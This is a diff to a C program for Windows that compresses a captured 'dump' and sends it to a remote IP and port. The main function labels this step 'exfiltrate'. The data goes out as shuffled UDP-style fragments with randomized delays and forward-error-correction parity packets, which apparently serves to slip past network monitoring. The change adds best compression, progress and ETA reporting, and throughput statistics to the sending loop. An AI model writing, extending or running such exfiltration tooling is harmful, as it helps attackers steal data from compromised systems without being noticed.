@@ -262,7 +262,7 @@ static int CompressBuffer(const char *in, size_t inSz, char **out, size_t *outSz
     uLong bound = compressBound(inSz);
     *out = malloc(bound);
     if (!*out) return Z_MEM_ERROR;
-    int r = compress((Bytef*)*out, &bound, (const Bytef*)in, inSz);
+    int r = compress2((Bytef*)*out, &bound, (const Bytef*)in, inSz, Z_BEST_COMPRESSION);
     if (r == Z_OK) *outSz = bound;
     else free(*out);
     return r;
@@ -406,9 +406,15 @@ static int SendCompressedDump(const char *ip, int port,
                               const char *data, size_t dataSize) {
     int totalFrags = (int)((dataSize + FRAGMENT_DATA_SIZE - 1) / FRAGMENT_DATA_SIZE);
 
+    int numBlocks = (totalFrags + BLOCK_K - 1) / BLOCK_K;
+    int totalFEC = numBlocks * BLOCK_M;
+    int totalPkts = totalFrags + totalFEC;
+    float avgDelay = (g_profile->delay_min + g_profile->delay_max) / 2.0f;
+    float etaSec = (totalPkts * avgDelay) / 1000.0f;
+
     // --- send header ---
     SendHeader(ip, port, (uint32_t)totalFrags, (uint32_t)dataSize);
-    printf("[+] Header: %d fragments, %zu bytes.\n", totalFrags, dataSize);
+    printf("[+] %d data + %d FEC = %d packets, ETA ~%.0fs\n", totalFrags, totalFEC, totalPkts, etaSec);
     Sleep(50);
 
     // --- shuffle send order ---
@@ -419,6 +425,9 @@ static int SendCompressedDump(const char *ip, int port,
         int t = order[i]; order[i] = order[j]; order[j] = t;
     }
 
+    DWORD t0 = GetTickCount();
+    int sent = 0;
+
     // --- send data fragments ---
     for (int k = 0; k < totalFrags; k++) {
         int seq = order[k];
@@ -426,6 +435,15 @@ static int SendCompressedDump(const char *ip, int port,
         int rem = MIN((int)dataSize - off, FRAGMENT_DATA_SIZE);
         SendDataFragment(ip, port, (uint32_t)seq,
                          (const uint8_t*)data + off, rem > 0 ? rem : 0);
+        sent++;
+        if (sent % 5000 == 0 || sent == totalFrags) {
+            DWORD elapsed = GetTickCount() - t0;
+            float pps = elapsed > 0 ? (sent * 1000.0f / elapsed) : 0;
+            float remSec = pps > 0 ? (totalPkts - sent) / pps : 0;
+            printf("\r[*] %d/%d (%.1f%%) %.0f pkt/s ETA %.0fs   ",
+                   sent, totalPkts, sent * 100.0f / totalPkts, pps, remSec);
+            fflush(stdout);
+        }
         int d = g_profile->delay_max - g_profile->delay_min;
         Sleep(d > 0 ? (rand() % (d + 1)) + g_profile->delay_min : g_profile->delay_min);
     }
@@ -437,7 +455,6 @@ static int SendCompressedDump(const char *ip, int port,
     while (blockStart < totalFrags) {
         int k_block = MIN(BLOCK_K, totalFrags - blockStart);
 
-        // gather fragments for this block
         uint8_t fragBuf[BLOCK_K][FRAGMENT_DATA_SIZE];
         memset(fragBuf, 0, sizeof(fragBuf));
         for (int i = 0; i < k_block; i++) {
@@ -446,14 +463,13 @@ static int SendCompressedDump(const char *ip, int port,
             if (rem > 0) memcpy(fragBuf[i], data + off, rem);
         }
 
-        // encode parity
         uint8_t parBuf[BLOCK_M][FRAGMENT_DATA_SIZE];
         memset(parBuf, 0, sizeof(parBuf));
         rs_encode_block(fragBuf, k_block, parBuf, BLOCK_M);
 
-        // send parity fragments
         for (int j = 0; j < BLOCK_M; j++) {
             SendFECFragment(ip, port, blockIdx, (uint32_t)j, parBuf[j]);
+            sent++;
             int d = g_profile->delay_max - g_profile->delay_min;
             Sleep(d > 0 ? (rand() % (d + 1)) + g_profile->delay_min : g_profile->delay_min);
         }
@@ -462,7 +478,9 @@ static int SendCompressedDump(const char *ip, int port,
         blockStart += k_block;
     }
 
-    printf("[+] All data + FEC sent.\n");
+    DWORD totalMs = GetTickCount() - t0;
+    printf("\r[+] Done: %d packets in %.1fs (%.0f pkt/s)          \n",
+           totalPkts, totalMs / 1000.0f, totalPkts * 1000.0f / (totalMs > 0 ? totalMs : 1));
     return totalFrags;
 }
 
@@ -601,7 +619,7 @@ int main(int argc, char **argv) {
         printf("[!] Compression failed.\n"); free(dumpBuf); return 1;
     }
     free(dumpBuf);
-    printf("[+] Compressed to %zu bytes.\n", compSz);
+    printf("[+] Compressed to %zu bytes (%.1f%% ratio).\n", compSz, compSz * 100.0 / dumpSz);
 
     // --- exfiltrate ---
     int total = SendCompressedDump(target_ip, target_port, compBuf, compSz);
